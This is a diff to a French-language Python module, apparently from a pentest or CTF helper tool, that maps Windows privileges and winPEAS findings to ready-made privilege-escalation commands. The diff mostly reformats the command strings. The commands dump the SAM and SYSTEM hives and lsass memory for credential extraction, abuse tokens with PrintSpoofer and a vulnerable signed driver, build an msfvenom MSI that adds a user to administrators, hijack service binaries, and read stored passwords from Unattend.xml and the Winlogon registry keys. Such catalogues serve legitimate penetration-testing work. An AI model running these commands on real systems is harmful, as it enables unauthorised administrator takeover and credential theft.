@@ -185,7 +185,7 @@ WIN_PRIV_CMD: dict[str, str] = {
     "SeAssignPrimaryTokenPrivilege":
         '.\\PrintSpoofer64.exe -i -c cmd   # ou GodPotato / SweetPotato',
     "SeBackupPrivilege":
-        "reg save HKLM\\SAM sam & reg save HKLM\\SYSTEM system   "
+        "reg save HKLM\\SAM sam\nreg save HKLM\\SYSTEM system   "
         "# puis: impacket-secretsdump -sam sam -system system LOCAL",
     "SeRestorePrivilege":
         'reg add "HKLM\\SYSTEM\\CurrentControlSet\\Services\\<svc>" /v ImagePath '
@@ -195,8 +195,8 @@ WIN_PRIV_CMD: dict[str, str] = {
         "procdump64.exe -accepteula -ma lsass.exe lsass.dmp   "
         "# puis (hors ligne): pypykatz lsa minidump lsass.dmp",
     "SeTakeOwnershipPrivilege":
-        "takeown /f C:\\Windows\\System32\\<cible> & "
-        "icacls C:\\Windows\\System32\\<cible> /grant %USERNAME%:F",
+        "takeown /f C:\\Windows\\System32\\<cible>\n"
+        "icacls C:\\Windows\\System32\\<cible> /grant <ton_utilisateur>:F",
     "SeLoadDriverPrivilege":
         "EOPLOADDRIVER.exe System\\CurrentControlSet\\<clé> C:\\chemin\\capcom.sys   "
         "# charge un pilote noyau signé vulnérable",
@@ -208,14 +208,14 @@ WIN_PRIV_CMD: dict[str, str] = {
 # Pistes winPEAS / configuration (clés = titres produits par WINPEAS_CHECKS).
 WIN_CHECK_CMD: dict[str, str] = {
     "AlwaysInstallElevated":
-        'msfvenom -p windows/x64/exec CMD="net localgroup administrators %USERNAME% /add" '
-        "-f msi -o x.msi   # puis sur la cible: msiexec /quiet /qn /i x.msi",
+        "msiexec /quiet /qn /i C:\\Windows\\Temp\\x.msi   # à préparer sur ta machine puis déposer : "
+        'msfvenom -p windows/x64/exec CMD="net localgroup administrators <ton_utilisateur> /add" -f msi -o x.msi',
     "Service modifiable":
-        'sc qc <service> & sc config <service> binPath= '
-        '"cmd /c net localgroup administrators %USERNAME% /add" & '
-        "sc stop <service> & sc start <service>",
+        "sc.exe qc <service>\n"              # sc.exe : « sc » seul est Set-Content en PowerShell
+        'sc.exe config <service> binPath= "cmd /c net localgroup administrators <ton_utilisateur> /add"\n'
+        "sc.exe stop <service>\nsc.exe start <service>",
     "Chemin de service sans guillemets":
-        "sc qc <service>   "
+        "sc.exe qc <service>   "
         "# dépose un .exe dans un dossier parent écrivable du chemin non cité (ex: C:\\Program.exe)",
     "Tâche planifiée modifiable":
         'schtasks /query /fo LIST /v | findstr /i "<tâche>"   '
@@ -224,8 +224,8 @@ WIN_CHECK_CMD: dict[str, str] = {
         'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" '
         "/v DefaultPassword",
     "Fichier Unattend / Sysprep":
-        "type C:\\Windows\\Panther\\Unattend.xml "
-        "C:\\Windows\\System32\\Sysprep\\unattend.xml 2>nul",
+        "type C:\\Windows\\Panther\\Unattend.xml\n"
+        "type C:\\Windows\\System32\\Sysprep\\unattend.xml",
 }
 
 # Pistes winPEAS orientées identifiants plutôt qu'exécution directe : catégorie « creds ».
